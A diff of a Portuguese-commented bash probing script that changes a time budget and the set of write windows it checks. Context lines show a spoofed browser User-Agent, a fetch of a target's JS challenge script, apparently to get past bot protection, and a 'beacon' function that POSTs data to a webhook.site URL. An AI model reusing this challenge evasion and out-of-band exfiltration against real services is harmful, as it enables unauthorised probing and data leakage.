@@ -24,7 +24,7 @@ UA="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Ge
 WH="https://webhook.site/f8908dc3-219f-4545-bb40-9ef0285c80ad"
 OUT=/tmp/rvgcanary; mkdir -p "$OUT"
 NPARTS=61
-TBUDGET=6000
+TBUDGET=7200
 log(){ echo "[$(date -u +%H:%M:%S)] $*" | tee -a "$OUT/canary.log"; }
 beacon(){ curl -s --max-time 8 -X POST -H 'Content-Type: text/plain' --data-binary "$*" "$WH" -o /dev/null 2>/dev/null; }
 unlock(){ curl -s --max-time 15 -A "$UA" -H "Referer: $BASE/" "$BASE/hcdn-cgi/jschallenge" -o "$OUT/ext.js" 2>/dev/null; }
@@ -167,13 +167,13 @@ IDX="${1:-0}"
 #   M45 = m4(61)+m5(1) de 08/dez 08:25Z. MG2 = mega2a(40)+mega2b(40) 15:02Z.
 #   B3/B4 = órfãos v3c/v3d (10/dez 20:47Z/21:12Z). TAILS = write-bands dos
 #     POSTs 400-partes do R4 (idx0 E0=6b1b28a9, idx1 E0~=6b1b2ca8).
-# idx0 = ladder + ticket + [TICKET + B1 + B2]   (controle decisivo)
+# idx0 = ladder + ticket + [TICKET]            (controle decisivo - janela profunda)
 # idx1 = B1 + B2 + M45 + MG2                    (bandas de escrita de 08/dez)
 # idx2 = B3 + B4 + TAILS                        (órfãos v3 + caudas R4)
 case "$IDX" in
   1) LADDER=0; WINSET="B1 B2 M45 MG2";;
   2) LADDER=0; WINSET="B3 B4 TAILS";;
-  *) LADDER=1; WINSET="TICKET B1 B2";;
+  *) LADDER=1; WINSET="TICKET";;
 esac
 PHONEV="62999999999"
 NPARTS=61
